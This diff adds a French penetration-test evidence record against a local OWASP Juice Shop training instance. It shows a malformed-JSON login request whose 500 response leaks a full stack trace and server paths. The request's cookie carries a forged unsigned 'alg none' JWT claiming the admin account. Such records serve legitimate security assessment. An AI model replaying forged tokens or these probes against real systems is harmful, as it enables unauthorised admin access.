@@ -1,0 +1,86 @@
+=== PREUVE T11 — erreur json malforme ===
+Date (UTC)   : 2026-12-02T18:43:55Z
+Cible        : http://127.0.0.1:3000
+Compte       : -
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A10:2025 Mishandling of Exceptional Conditions
+Observation  : réponse à un corps JSON malformé (status 500) : fuite de détails ?
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+POST http://127.0.0.1:3000/rest/user/login HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Type: application/json
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+Content-Length: 14
+
+{json invalide
+
+--- RÉPONSE ---
+HTTP/1.1 500 Internal Server Error
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Vary: Accept-Encoding
+Content-Encoding: gzip
+Date: Wed, 02 Dec 2026 18:43:55 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>SyntaxError: Expected property name or &#39;}&#39; in JSON at position 1 (line 1 column 2)</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));
+  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);
+  background-repeat: no-repeat;
+  color: #555;
+  -webkit-font-smoothing: antialiased;
+}
+h1, h2 {
+  font-size: 22px;
+  color: #343434;
+}
+h1 em, h2 em {
+  padding: 0 5px;
+  font-weight: normal;
+}
+h1 {
+  font-size: 60px;
+}
+h2 {
+  margin-top: 10px;
+}
+ul li {
+  list-style: none;
+}
+#stacktrace {
+  margin-left: 60px;
+}
+</style>
+  </head>
+  <body>
+    <div id="wrapper">
+      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>
+      <h2><em>500</em> SyntaxError: Expected property name or &#39;}&#39; in JSON at position 1 (line 1 column 2)</h2>
+      <ul id="stacktrace"><li> &nbsp; &nbsp;at JSON.parse (&lt;anonymous&gt;)</li><li> &nbsp; &nbsp;at jsonParser (/home/user/.local/opt/juice-shop_20.5.0/build/server.js:358:33)</li><li> &nbsp; &nbsp;at Layer.handle [as handle_request] (/home/user/.local/opt/juice-shop_20.5.0/node_modules/express/lib/router/layer.js:95:5)</li><li> &nbsp; &nbsp;at trim_prefix (/home/user/.local/opt/juice-shop_20.5.0/node_modules/express/lib/router/index.js:328:13)</li><li> &nbsp; &nbsp;at /home/user/.local/opt/juice-shop_20.5.0/node_modules/express/lib/router/index.js:286:9</li><li> &nbsp; &nbsp;at Function.process_params (/home/user/.local/opt/juice-shop_20.5.0/node_modules/express/lib/router/index.js:346:12)</li><li> &nbsp; &nbsp;at next (/home/user/.local/opt/juice-shop_20.5.0/node_modules/express/lib/router/index.js:280:10)</li><li> &nbsp; &nbsp;at /home/user/.local/opt/juice-shop_20.5.0/node_modules/body-parser/lib/read.js:137:5</li><li> &nbsp; &nbsp;at AsyncResource.runInAsyncScope (node:async_hooks:214:14)</li><li> &nbsp; &nbsp;at invokeCallback (/home/user/.local/opt/juice-shop_20.5.0/node_modules/raw-body/index.js:238:16)</li><li> &nbsp; &nbsp;at done (/home/user/.local/opt/juice-shop_20.5.0/node_modules/raw-body/index.js:227:7)</li><li> &nbsp; &nbsp;at IncomingMessage.onEnd (/home/user/.local/opt/juice-shop_20.5.0/node_modules/raw-body/index.js:287:7)</li><li> &nbsp; &nbsp;at IncomingMessage.emit (node:events:519:28)</li><li> &nbsp; &nbsp;at endReadableNT (node:internal/streams/readable:1698:12)</li><li> &nbsp; &nbsp;at process.processTicksAndRejections (node:internal/process/task_queues:89:21)</li></ul>
+    </div>
+  </body>
+</html>
+
